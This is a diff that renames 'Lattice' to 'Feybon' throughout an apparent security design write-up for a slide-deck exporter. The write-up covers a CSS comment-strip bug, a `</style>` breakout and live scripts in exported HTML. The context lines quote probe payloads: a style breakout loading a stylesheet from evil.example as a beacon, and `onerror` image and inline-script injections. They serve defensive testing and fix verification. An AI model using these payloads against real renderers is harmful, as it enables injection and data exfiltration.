@@ -97,7 +97,7 @@ other cannot see.
 ## 4. Verified, on the surface a human uses (HARD RULE #23)
 
 **Surface:** the built docs site served from `docs/dist`, driven in Chromium 131 through
-`window.LatticePlayground` — the shipped Rollup/esbuild bundles, the documented public API,
+`window.FeybonPlayground` — the shipped Rollup/esbuild bundles, the documented public API,
 the real `lib/palette/serialize.js` output, and the preview document assembled exactly as
 `single-slide-render.ts` assembles it. Same probe, same payload, two builds:
 
@@ -236,7 +236,7 @@ unknown `https://` one does.
 
 `lib/palette/chain.mjs:106` still carried the naive `replace(/\/\*[\s\S]*?\*\//g, '')` — the
 exact strip #1696 removed from the engine store, one level down, in the one path whose input
-is caller-supplied by construction (`lattice-emulator.js --css`). It cannot tell an opener
+is caller-supplied by construction (`feybon-emulator.js --css`). It cannot tell an opener
 from the same two characters inside a string, so `content: "/*"` followed by `@import
 'shared';` paired that opener with the next real closer and silently dropped the import.
 
@@ -258,7 +258,7 @@ documented CLI form. What is shared here is only the answer to "is this inside a
 which both must agree on and neither owns. §5's item (2) therefore remains open, by choice.
 
 **Evidence:** byte-identical to the old flattener over all **179** committed stylesheets, `dist/`
-included — `dist/lattice.css` is the DEFAULT layout sheet every render flattens, and the first cut
+included — `dist/feybon.css` is the DEFAULT layout sheet every render flattens, and the first cut
 of the test skipped it.
 
 That number took three tries, which is the point of writing it down. An early draft said "190",
@@ -282,7 +282,7 @@ as live code. CSS consumes an unterminated comment to end-of-input, so the walk'
 the correct one, and it is what the engine store already shipped.
 
 **End to end on the real CLI surface:** a `--css` sheet carrying the defect shape rendered to
-PDF through `lattice-emulator.js`. The shape needs all three parts, and the third is easy to
+PDF through `feybon-emulator.js`. The shape needs all three parts, and the third is easy to
 drop: `content: "/*"`, then `@import 'shared';`, then **a later real comment**. The old regex is
 LAZY — with no closing `*/` anywhere it matches nothing, strips nothing, and finds the import.
 It is the trailing banner that gives the string-borne opener something to pair with. With it,
@@ -302,7 +302,7 @@ restyle — the axis on which two earlier cuts of the theme-import work were rej
 regression; an O(n²) scan costing 20 s on a 1 MB sheet). So it was measured, and the first
 implementation was not good enough:
 
-| implementation | `dist/lattice.css` (1.5 MB) | with a `</style>` present |
+| implementation | `dist/feybon.css` (1.5 MB) | with a `</style>` present |
 |---|---|---|
 | regex `replace(/<\/style/gi, …)` | 0.91 ms | 2.27 ms |
 | **shipped** — hop-by-hop `indexOf` + charCode check | **0.13 ms** | **0.12 ms** |
@@ -362,7 +362,7 @@ measuring it found.
 
 ### 9.1 The sink, and the reachable input nobody had named
 
-`lattice-emulator.js` assembles the page's one deck `<style>` from three caller-influenced
+`feybon-emulator.js` assembles the page's one deck `<style>` from three caller-influenced
 strings, and embedded all three raw:
 
 | source | supplied by | reached the frame |
@@ -377,7 +377,7 @@ outputs — the emitted `.html`, the PDF render, and the `--player` file a recip
 
 ### 9.2 Measured, pre-fix and post-fix, on the real surface (HARD RULE #23)
 
-**Surface:** `node lattice-emulator.js <deck>.md out.html`, the emitted file then opened in
+**Surface:** `node feybon-emulator.js <deck>.md out.html`, the emitted file then opened in
 the real Chromium at `$CHROME_PATH` (131.0.6778.204) — the artifact a recipient
 double-clicks, not a harness. Payload: `</style><link rel="stylesheet"
 href="https://evil.example/beacon.css">`, inside a **well-formed CSS comment**, with the
@@ -425,7 +425,7 @@ reached from the CLI: exfil in each opened copy, not key theft (the player's
 
 At the emulator's **assembly**, upstream of `caps.parseHtml`. Fixing it inside
 `lib/export/player-core.mjs` cannot work: that assembler receives a parsed DOM, so the
-breakout is already resolved before it can see it. `lattice-emulator.js` is CommonJS and the
+breakout is already resolved before it can see it. `feybon-emulator.js` is CommonJS and the
 guard is ESM; `require()` of an `.mjs` is native on the pinned engines and already the house
 idiom (`leading-is.js`, `comment-directive.js`, `boundary-parser.js`, `math-block-rule.js`).
 
@@ -501,7 +501,7 @@ field, at the same byte offsets, and with `generatedAt` normalized the before/af
 compare equal. The noise floor was measured first precisely so the claim would mean something.
 
 **One trap, worth the sentence it costs.** The first A/B was taken against `git show
-main:lattice-emulator.js` and showed the PDF shrinking by 26 bytes AND turning from
+main:feybon-emulator.js` and showed the PDF shrinking by 26 bytes AND turning from
 nondeterministic to deterministic — which reads exactly like a real byte-identity violation,
 and cost an hour of bisecting four hunks to chase. It was the *reference* that was wrong:
 local `main` was stale by a long way, and decompressing the one differing PDF object stream
@@ -514,9 +514,9 @@ individually, and it is how the wrong reference was caught rather than shipped a
 ### 9.5 The gate now walks the export pipeline
 
 `checkDocumentStyleSinks` walked `docs/src` and nothing else, so neither
-`lattice-emulator.js` nor `lib/export/**` was scanned at all and this gap could have recurred
+`feybon-emulator.js` nor `lib/export/**` was scanned at all and this gap could have recurred
 in silence. The roots are now `DOC_STYLE_SINK_ROOTS` — `docs/src`, `lib/export`,
-`lattice-emulator.js` — which is the line at "ships", not at "exists". Measured before
+`feybon-emulator.js` — which is the line at "ships", not at "exists". Measured before
 committing to it, per the same discipline that set the `docs/src` marker at 5 files rather
 than 22: the document-assembler marker selects **2** files outside `docs/src` under these
 roots, both genuine, where a whole-repo walk selects **14** outside `docs/src` — the other 12
@@ -547,7 +547,7 @@ having, but they were never part of what the test proved. Caught by the checker.
 **A third shape the document marker cannot see, and the gate that closes it.** A module that
 assembles no document at all, takes CSS back OUT of one, prunes it, and re-wraps it is invisible
 to `checkDocumentStyleSinks`. There were **two** such sites and they are twins — the CLI's
-(`lattice-emulator.js`) and the browser's (`player-prune-browser.ts`). The first cut of this
+(`feybon-emulator.js`) and the browser's (`player-prune-browser.ts`). The first cut of this
 work guarded one of the two; §9.7 is what that cost. `checkCssTreeRewrapSinks` now checks both,
 and — unlike every other arm of #22 — it checks **per site, not per file**. That is the point of
 adding a check rather than widening one: both files rebuild two elements each and call the guard
@@ -622,7 +622,7 @@ the re-wrap owns it* — is true of **two** identical twins, and the first cut g
 
 | | site | first cut |
 |---|---|---|
-| CLI | `lattice-emulator.js` prune re-wrap | guarded |
+| CLI | `feybon-emulator.js` prune re-wrap | guarded |
 | browser | `docs/src/components/studio/player-prune-browser.ts` | **not** |
 
 The browser twin's own header calls it "the app-side twin of the CLI emulator's
@@ -819,7 +819,7 @@ policy, so a policy change owes one test that does not stub it.
 `.html` as written, and #2558's brief asked whether that was a hole or a decision: a slide
 holding `<img src=x onerror="top.p=1">` exports to a file that runs the handler.
 
-**Measured on the real surface.** `node lattice-emulator.js deck.md out.html`, the file opened in
+**Measured on the real surface.** `node feybon-emulator.js deck.md out.html`, the file opened in
 Chromium 131.0.6778.204 from `file://`, with an `onerror` image and an inline
 `<script>window.q=1</script>` on one slide:
 
@@ -849,7 +849,7 @@ where the emulator applies the live document's CSP, on the final bytes):
       To hand the deck to someone, export with --player: it sanitizes the slides and runs under a strict CSP.
 ```
 
-It counts executable `<script>` elements without the engine's `data-lattice-script` marker,
+It counts executable `<script>` elements without the engine's `data-feybon-script` marker,
 `on…=` attributes, `srcdoc` frames and `javascript:` URLs. It is text matching, not a parse, and
 it errs toward warning: an attribute value that contains ` onclick=` counts once too many.
 It warns for the `.html` sidecar written beside every PDF, PPTX and PNG too. That was the
@@ -870,7 +870,7 @@ the CSP.
 **The PDF render gives a deck's script nothing an opened page lacks.** The red team checked the
 launch: `--no-sandbox` plus the offline set (`lib/core/offline-chromium.js`), with no
 `--allow-file-access-from-files` and no `--disable-web-security`. The three functions the page
-can call are fenced to the deck folder and the Lattice install by real path, and return only
+can call are fenced to the deck folder and the Feybon install by real path, and return only
 images and fonts (`lib/export/pdf-asset-reader.js`). `--allow-remote` drops the offline set,
 which is the exporter's own choice.
 
@@ -909,10 +909,10 @@ image either: CodeQL's incomplete-scheme check flagged the first cut, which knew
 re-point the bundle's relative runtime `<script src>` tags at another host, and a
 `<meta http-equiv=refresh>`, which navigates the render away (the inversion pass found the
 first). It runs after the previous runtime block comes off
-and before the new one goes on, so Lattice's own three tags stay. Fenced, indented and inline
+and before the new one goes on, so Feybon's own three tags stay. Fenced, indented and inline
 code stay byte-identical: they render as escaped text. `withRuntimeScriptsReport` returns what
 it removed, counted after the previous export's runtime block comes off, so a re-export does not
-report Lattice's own tags. The CLI prints it, the Studio's Share sheet puts it in the toast, and
+report Feybon's own tags. The CLI prints it, the Studio's Share sheet puts it in the toast, and
 the bundle's README says the trailing tags are the only scripts.
 
 **How the strip knows it worked.** Finding inline code spans in raw markdown is a parse, and a
@@ -941,7 +941,7 @@ again.
 **Cost, measured over every shipped deck.** Of the 418 tracked decks with `marp: true` in their
 front matter, 415 bundle unchanged. The other three (`examples/gallery-jargon.md`,
 `lib/layouts/diagram/diagram/diagram.gallery.md` and the baseline `gallery.md`) lose only their
-editor-preview loader tags: `<script src="../dist/lattice-runtime.js">` and its Mermaid sibling.
+editor-preview loader tags: `<script src="../dist/feybon-runtime.js">` and its Mermaid sibling.
 Those tags pointed outside the bundle, which carries its own runtime block. (`kit/Sample-Deck.md`
 carries the runtime block itself, which the bundle already strips and re-appends, so it reports
 nothing.) The strip takes 148 ms over all 418 decks. The documented feature in design/skill.md §
@@ -996,7 +996,7 @@ is text matching backed by a render check, not a DOM sanitizer, because its outp
 a tag nobody remembered (as `<base>` nearly was) breaks it quietly. An allowlist removes the
 class: load the runtime through a marp-cli `engine:` plugin in `marp.config.cjs` instead of raw
 `<script>` tags, then set marp-core's `html` option to an allowlist of the tags and attributes
-Lattice decks use. It costs every deck that uses unusual HTML, and the allowlist needs keeping.
+Feybon decks use. It costs every deck that uses unusual HTML, and the allowlist needs keeping.
 Logged in `followups.d/` rather than built in this PR; built in § 13.
 
 
@@ -1017,7 +1017,7 @@ note: |
 ---
 
 <img src=x onerror="document.title='pwned'">
-<div data-lattice-hydrate="function-plot" data-lattice-config="…" data-lattice-settle="pending"></div>
+<div data-feybon-hydrate="function-plot" data-feybon-config="…" data-feybon-settle="pending"></div>
 ````
 
 The independent checker on #2578's first draft found it and ran it through `tools/export-marp.js`,
@@ -1104,7 +1104,7 @@ on `main` and on this branch and rendered to HTML with each bundle's own config:
 
 `examples/inline-icons.md` through the bundle to PDF, light and dark: all 18 pages are pixel-identical to
 `main`'s config (`compare -metric AE -fuzz 2%`, 0 px). The first comparison showed every icon missing on
-`main`. That was the test worktree, which lacked the built `lattice-plugin-icons.js`, not the code.
+`main`. That was the test worktree, which lacked the built `feybon-plugin-icons.js`, not the code.
 
 **Pinned against the real thing.** `test/integration/export/marp-bundle-author-script.test.js` gains an
 `allowlist` arm: the UNSTRIPPED probe deck plus the bundle's trailing block, through the bundle's config.
@@ -1158,7 +1158,7 @@ slide still loads Mermaid.
 **What it does not change.** The Marp kit (`tools/build-marp-kit.js`) keeps `html: true`. Its decks are
 the author's own, written in the kit, and no producer strips them. `--html` on marp-cli's command line
 replaces the config's list with "everything", so the bundle's README and the agent kit say to render a
-bundle with its own `npm run pdf`. A hand-edited deck that appends a forged `application/lattice-*` data
+bundle with its own `npm run pdf`. A hand-edited deck that appends a forged `application/feybon-*` data
 block after the bundle's own wins the runtime's last-block read. That bypasses only the producer's
 front-matter cleaning, and only for a file the recipient edited themselves.
 
@@ -1193,10 +1193,10 @@ and pinned in `marp-bundle-author-script.test.js`, whose new arms fail on the en
   trailer now opens with a guard comment carrying every terminator markdown-it reads
   (`</pre></script></style></textarea> ?> ]]> -->`), so an open block ends there; re-export matches
   it by its fixed opening, so a reworded guard never stacks and an author comment that merely starts
-  "Lattice: ends" is kept.
+  "Feybon: ends" is kept.
 - *The trailer's comments were speaker notes.* `marp --notes` printed the front-matter snapshot note;
   the guard and the lint switch would have joined it. The engine now marks the bundle's own comments
-  as parsed before Marpit collects notes (an author comment that begins `Lattice:` is hidden the same
+  as parsed before Marpit collects notes (an author comment that begins `Feybon:` is hidden the same
   way). A Marpit without that rule only shows them again.
 - *The report now names a `<title>` left open across a slide break* (`refusedHtml(...).unclosed`), read
   in document order as the browser reads it, because the slides it swallows are the author's to fix.
@@ -1213,13 +1213,13 @@ The other was this: **whether the sidecar should be written at all** when nobody
 `.html`. That is the owner's call, because it changes what every export leaves behind. The owner
 decided: **delete it.**
 
-**The problem it fixes.** An author who runs `lattice deck.md deck.pdf` asked for a PDF. They
+**The problem it fixes.** An author who runs `feybon deck.md deck.pdf` asked for a PDF. They
 also got `deck.html` — a file that keeps the deck's own raw HTML and runs its `<script>` and
 `on…` handlers when anyone opens it (§ 10's table: `window.p` and `window.q` both set from the
 plain `.html`). The § 10 warning named the hazard; it did not remove it. The file sat beside the
 PDF, unasked for, live.
 
-**What ships.** `removeSidecarHtml()` (`lattice-emulator.js`) unlinks the sidecar after a
+**What ships.** `removeSidecarHtml()` (`feybon-emulator.js`) unlinks the sidecar after a
 successful raster. It is a byproduct — Chrome prints the PDF from `file://<out>.html` — and
 nothing the caller asked for needs it once the raster is written. The delete is best-effort: a
 failing `unlink` never fails an otherwise good export.
@@ -1232,7 +1232,7 @@ wants:
   and `<out>.html` is the deliverable the player verifiers (`tools/verify-player-input.mjs`,
   `tools/verify-narrated-player.mjs`) read;
 - `--player`, `--fluid` or `--read` rewrote the file into a deliverable viewer after the raster;
-- `--keep-html` (or `LATTICE_KEEP_HTML=1`) asks to keep it — the opt-in.
+- `--keep-html` (or `FEYBON_KEEP_HTML=1`) asks to keep it — the opt-in.
 
 A reader that needs the live sidecar opts in, rather than every export leaving a live file
 behind for the ones that do not. Our own tools and tests that inspect the sidecar pass
@@ -1240,8 +1240,8 @@ behind for the ones that do not. Our own tools and tests that inspect the sideca
 that read the sidecar beside a raster (`export-remote-subresource.test.js`'s raster probe, the
 strip-notes and author-script export tests) opt in by name.
 
-**Measured.** With the sidecar gone by default: `lattice deck.md deck.pdf` leaves `deck.pdf` and
-no `deck.html`; `--keep-html`, `LATTICE_KEEP_HTML=1`, an `.html` output, an extensionless output,
+**Measured.** With the sidecar gone by default: `feybon deck.md deck.pdf` leaves `deck.pdf` and
+no `deck.html`; `--keep-html`, `FEYBON_KEEP_HTML=1`, an `.html` output, an extensionless output,
 `--player` and `--fluid` each leave the `.html`; a `.png` and a `.pptx` export each delete it.
 The integration export tier is green with the readers opted in.
 
@@ -1269,7 +1269,7 @@ the CLI and the Studio both run it:
 - It finds the math the way the engine does (commonmark, raw HTML on, the math plugin's own rules
   at their own anchors) and typesets each `$…$`, `$$…$$` and math fence with the engine's own
   renderers (`math.render.js`: KaTeX, `trust` off, MathML included). The bundle's math is now the
-  bytes Lattice draws.
+  bytes Feybon draws.
 - `canonicalKatexHtml` does not trust KaTeX's output as text. It reads it with a strict whole-string
   grammar: KaTeX's own tags and attributes (measured on the shipped decks' 281 spans and a
   ~110-command stress corpus), every value quoted and free of `<` and `>`, a style grammar with named
@@ -1290,7 +1290,7 @@ the CLI and the Studio both run it:
 - The HTML list (§ 13) gains the MathML a baked equation carries. It still excludes `maction`,
   `mglyph`, `annotation-xml` and every URL attribute on MathML.
 
-KaTeX's CSS and fonts already ride in the bundle's `lattice.css`, so the bake adds no files.
+KaTeX's CSS and fonts already ride in the bundle's `feybon.css`, so the bake adds no files.
 
 **Measured, real marp-cli and Chromium, with a local listener.** The same probe deck exported by
 `main` and by this branch:
@@ -1301,7 +1301,7 @@ KaTeX's CSS and fonts already ride in the bundle's `lattice.css`, so the bake ad
 | this branch | none | none | 0 | 3 |
 
 `lib/layouts/math/math/math.gallery.md` through the bundle, light and dark, 17 pages: the
-equations now match Lattice's own render slide for slide. `main`'s MathJax bundle set them in
+equations now match Feybon's own render slide for slide. `main`'s MathJax bundle set them in
 different metrics (smaller, and slide 5's QED box wrapped to its own line). The function-plot fence
 on slide 7 still shows as code: the pre-existing gap #2589 recorded.
 
@@ -1315,9 +1315,9 @@ MathJax nothing to typeset. No arm runs a handler or makes a request. The unit s
 **What it costs.**
 
 - **The TeX is no longer editable in the bundle.** It survives in each equation's `<annotation>`.
-  The bundle README and `AGENTS.md` say to edit math in the Lattice source and re-export.
+  The bundle README and `AGENTS.md` say to edit math in the Feybon source and re-export.
 - **Prose dollars read `\$400M` in the bundle's source.** They render unchanged.
-- **The bundle's math looks like Lattice's, not MathJax's.** That changes the pixels of every math
+- **The bundle's math looks like Feybon's, not MathJax's.** That changes the pixels of every math
   deck's bundle against `main`, toward the engine's own render. The two `marp-fidelity.js` math rows
   (typesetting, accessibility) and the math-fence row move from `unmirrored` to `baked`.
 - **A long display equation is not reflowed** in a non-16:9 bundle (`family: 'wide'`). It was not
